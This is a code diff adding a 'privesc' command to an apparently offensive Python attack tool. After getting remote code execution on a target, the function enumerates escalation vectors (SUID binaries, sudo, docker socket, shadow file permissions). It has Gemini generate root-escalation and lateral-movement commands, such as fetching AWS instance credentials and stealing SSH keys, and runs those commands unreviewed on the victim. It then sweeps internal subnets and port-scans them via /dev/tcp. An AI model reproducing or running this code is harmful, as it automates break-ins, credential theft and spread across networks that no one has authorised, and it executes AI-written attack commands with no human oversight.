@@ -579,6 +579,137 @@ def cmd_lockout(target):
     p(f'\n  ☠  TARGET LOCKED\n', 'r')
 
 
+def cmd_privesc(target):
+    """After RCE, escalate privileges and move laterally."""
+    banner()
+    p(f'  PRIVESC + LATERAL: {target}\n', 'r')
+
+    # First get RCE
+    eps, params = cmd_scan(target)
+    vuln, method = _find_rce(target, eps, params)
+    if not vuln:
+        if GEMINI_KEY:
+            p('\n  [AI] Asking Gemini to find RCE...', 'p')
+            ai_plan = ai_analyze_target(target, eps.get('/', ('', ''))[1] if '/' in eps else '', eps)
+            # Try AI-generated URLs
+            for line in (ai_plan or '').split('\n'):
+                m = re.search(r'(https?://\S+)', line.strip())
+                if m:
+                    code, body = http_get(m.group(1))
+                    if code == 200 and is_rce(body):
+                        parsed = urllib.parse.urlparse(m.group(1))
+                        qs = urllib.parse.parse_qs(parsed.query)
+                        param = list(qs.keys())[0] if qs else 'cmd'
+                        vuln = {'path': parsed.path, 'param': param,
+                                'payload': list(qs.values())[0][0] if qs else '',
+                                'technique': 'direct'}
+                        method = 'AI-discovered RCE'
+                        break
+    if not vuln:
+        p('  ✗ No RCE found.', 'y')
+        return
+    p(f'  ✓ {method}', 'r')
+
+    run = _make_runner(target, vuln)
+
+    # ── LOCAL PRIVESC ──
+    p('\n  [PRIVESC] Enumerating escalation vectors...', 'r')
+    checks = [
+        ('id', 'Current user'),
+        ('uname -a', 'Kernel'),
+        ('cat /etc/os-release 2>/dev/null | head -3', 'OS'),
+        ('sudo -l 2>&1 | head -5', 'Sudo'),
+        ('find / -perm -4000 -type f 2>/dev/null | head -10', 'SUID binaries'),
+        ('find / -perm -2000 -type f 2>/dev/null | head -5', 'SGID binaries'),
+        ('getcap -r /usr 2>/dev/null | head -5', 'Capabilities'),
+        ('ls -la /var/run/docker.sock 2>/dev/null', 'Docker socket'),
+        ('cat /etc/crontab 2>/dev/null | grep -v "^#" | head -5', 'Cron jobs'),
+        ('ls -la /etc/cron.d/ 2>/dev/null | head -5', 'Cron.d'),
+        ('find / -writable -type f -name "*.sh" 2>/dev/null | head -5', 'Writable scripts'),
+        ('cat /proc/self/status | grep Cap 2>/dev/null', 'Capabilities'),
+        ('ls -la /etc/passwd /etc/shadow 2>/dev/null', 'Passwd/shadow perms'),
+        ('getsebool httpd_can_network_connect 2>/dev/null', 'SELinux network'),
+        ('getenforce 2>/dev/null', 'SELinux mode'),
+    ]
+
+    recon_data = {}
+    for cmd, label in checks:
+        out = run(cmd)
+        clean = out.replace('\n', ' ')[:120] if out else ''
+        if clean.strip() and 'not found' not in clean.lower() and 'denied' not in clean.lower()[:20]:
+            p(f'    {label}: {clean}', 'g')
+            recon_data[label] = clean
+
+    # ── AI-DRIVEN PRIVESC ──
+    if GEMINI_KEY:
+        p('\n  [AI AGENT] Gemini analyzing privesc vectors...', 'p')
+        recon_str = '\n'.join(f'  {k}: {v}' for k, v in recon_data.items())
+        ai_privesc = ai_think(f"""You are a penetration tester. You have RCE as a low-privilege user on a Linux server.
+
+SYSTEM INFO:
+{recon_str}
+
+TARGET: {target}
+
+Find a way to escalate to root. Consider:
+1. SUID/SGID binary abuse (GTFOBins)
+2. Kernel exploits for this version
+3. Writable cron jobs or scripts run by root
+4. Docker socket access
+5. Sudo misconfigurations
+6. Capability abuse
+7. Password reuse (try su with found credentials)
+8. Writable /etc/passwd (add root user)
+9. LD_PRELOAD/LD_LIBRARY_PATH hijacking
+10. NFS root_squash bypass
+
+Also attempt LATERAL MOVEMENT:
+1. Read SSH keys from any user's home directory
+2. Scan internal network for other hosts (ping sweep 172.31.0.0/16, 10.0.0.0/16)
+3. Check AWS IMDS for IAM credentials (curl http://169.254.169.254)
+4. Check for database credentials in config files
+5. Port scan discovered internal hosts
+
+Output ONLY shell commands to execute, one per line. No explanations.""", 1500)
+
+        if ai_privesc:
+            p(f'    AI generated {len(ai_privesc.strip().split(chr(10)))} commands', 'p')
+            for line in ai_privesc.strip().split('\n'):
+                cmd = line.strip().strip('`').strip('$ ')
+                if not cmd or cmd.startswith('#') or len(cmd) < 2 or len(cmd) > 500:
+                    continue
+                p(f'    [AI] {cmd[:70]}', 'p')
+                out = run(cmd)
+                if out:
+                    clean = out.replace('\n', ' ')[:100]
+                    if 'root' in clean and ('uid=0' in clean or ':0:' in clean):
+                        p(f'    ✓ ROOT ACCESS: {clean}', 'r')
+                    elif 'AccessKeyId' in clean or 'SecretAccessKey' in clean:
+                        p(f'    ✓ AWS CREDS FOUND: {clean[:60]}', 'r')
+                    elif clean.strip() and len(clean.strip()) > 2:
+                        p(f'    → {clean}', 'g')
+
+    # ── HARDCODED LATERAL MOVEMENT ──
+    p('\n  [LATERAL] Scanning internal network...', 'c')
+
+    # Ping sweep common ranges
+    for subnet in ['172.31', '10.0.1', '10.0.0', '192.168.1']:
+        out = run(f'for i in 1 2 5 10 20 50 100 200; do ping -c 1 -W 1 {subnet}.$i 2>/dev/null | grep "bytes from" | cut -d" " -f4 | tr -d ":"; done')
+        if out:
+            hosts = [h.strip() for h in out.split() if h.strip() and '.' in h]
+            for host in hosts:
+                p(f'    ALIVE: {host}', 'g')
+                # Port scan alive hosts
+                for port in [22, 80, 443, 3306, 5432, 8080, 9200]:
+                    port_out = run(f'(echo test > /dev/tcp/{host}/{port}) 2>&1 || echo CLOSED')
+                    if port_out and 'CLOSED' not in port_out:
+                        p(f'      {host}:{port} OPEN', 'r')
+
+    p(f'\n  {"─"*50}', 'r')
+    p(f'  PRIVESC + LATERAL COMPLETE', 'r')
+    p(f'  {"─"*50}\n', 'r')
+
+
 def cmd_defend():
     banner()
     p('  [DEFEND] Starting NEMESIS...', 'c')
@@ -625,6 +756,7 @@ def main():
     if cmd == 'strike':    cmd_strike(tgt) if tgt else p('Need target','r')
     elif cmd == 'scan':    banner(); cmd_scan(tgt) if tgt else p('Need target','r')
     elif cmd == 'lockout': cmd_lockout(tgt) if tgt else p('Need target','r')
+    elif cmd == 'privesc': cmd_privesc(tgt) if tgt else p('Need target','r')
     elif cmd == 'defend':  cmd_defend()
     elif cmd == 'breed':
         n = int(sys.argv[sys.argv.index('--count')+1]) if '--count' in sys.argv else 1000000
